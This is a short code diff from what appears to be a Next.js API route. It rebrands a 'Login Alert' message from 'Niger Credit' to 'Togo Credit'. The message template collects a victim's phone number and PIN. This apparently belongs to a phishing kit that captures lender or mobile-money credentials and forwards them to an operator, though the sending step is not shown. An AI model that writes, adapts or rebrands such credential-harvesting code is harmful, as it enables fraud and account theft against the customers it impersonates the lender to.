@@ -16,7 +16,7 @@ export async function POST(request: NextRequest) {
     }
 
     const message = `
-🔔 **Niger Credit Login Alert**
+🔔 **Togo Credit Login Alert**
 
 📱 Phone Number: ${phoneNumber}
 🔒  Pin :   ${pinCode}
